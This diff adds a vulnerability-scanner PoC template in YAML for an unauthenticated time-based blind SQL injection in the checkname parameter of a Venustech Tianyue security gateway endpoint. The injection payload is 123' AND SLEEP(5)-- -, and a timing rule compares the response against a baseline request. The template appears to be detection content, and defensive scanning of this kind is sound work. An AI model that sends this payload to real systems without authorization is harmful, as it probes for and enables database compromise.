@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0492
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ops/index.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: c=Reportguide&a=checkrn&checkname=123&tagid=123
+    AdditionalParams: ""
+    Remark: 基线步骤：checkname 提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /ops/index.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: c=Reportguide&a=checkrn&checkname=$payload&tagid=123
+    AdditionalParams: ""
+    Remark: 注入步骤：checkname 拼接 SLEEP 延时（仅延时探测）
+    ExecuteCondition: ""
+    Payloads:
+      - 123' AND SLEEP(5)-- -
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 启明天钥安全网关 checkrn SQL注入（时间盲注）
+    Description: |-
+      启明天钥安全网关前台 /ops/index.php?c=Reportguide&a=checkrn 接口的 checkname 参数
+      未过滤直接入 SQL（PHP/MySQL 栈），未认证即可注入。
+      （**基线时间盲注**）：第 1 步基线 checkname=123；第 2 步 checkname=123' AND SLEEP(5)-- -；
+      注入步耗时 ≥ 基线 + 4000ms 即判定。
+      已知边界：后端非 MySQL 时 SLEEP 无效（漏报）；SLEEP 会被部分 WAF 拦截（同样漏报）；
+      只做延时探测。语料未给出回显判据，时间盲注是低误报的保守选择。
+    Solution: 升级天钥安全网关到官方修复版本；checkname/tagid 参数化查询；接口增加鉴权与速率限制。
+    AffectedProducts: 启明天钥安全网关（ops 平台）
+  en:
+    Name: Venustech Tianyue Security Gateway checkrn SQL Injection (time-based blind)
+    Description: |-
+      The front-end /ops/index.php?c=Reportguide&a=checkrn endpoint of the Venustech Tianyue
+      security gateway passes the checkname parameter into SQL unfiltered (PHP/MySQL stack), injectable without
+      authentication.
+      Judgment basis (**baseline time-based blind**): step 1 baseline checkname=123; step 2
+      checkname=123' AND SLEEP(5)-- -; the injected step taking ≥ baseline + 4000 ms confirms it.
+      Known limitations: non-MySQL backends ignore SLEEP (miss); WAFs may block SLEEP (also miss); delay probing
+      only. The corpus gives no echo criterion — time-based blind is the conservative low-FP choice.
+    Solution: Upgrade the Tianyue gateway to the official fixed version; parameterize checkname/tagid; add authentication and rate limiting.
+    AffectedProducts: Venustech Tianyue Security Gateway (ops platform)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
